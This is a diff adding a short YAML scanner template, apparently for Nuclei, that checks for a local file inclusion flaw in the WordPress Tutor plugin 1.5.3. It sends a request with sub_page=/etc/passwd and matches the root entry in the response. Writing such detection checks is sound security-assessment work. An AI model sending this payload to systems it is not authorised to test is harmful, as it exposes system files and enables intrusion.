@@ -1,0 +1,24 @@
+id: wp-tutor-lfi
+info:
+  name: WordPress tutor 1.5.3 - Local File Inclusion
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/tutor/views/pages/instructors.php?sub_page=/etc/passwd'
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+fingerprint:
+  technologies:
+  - wordpress
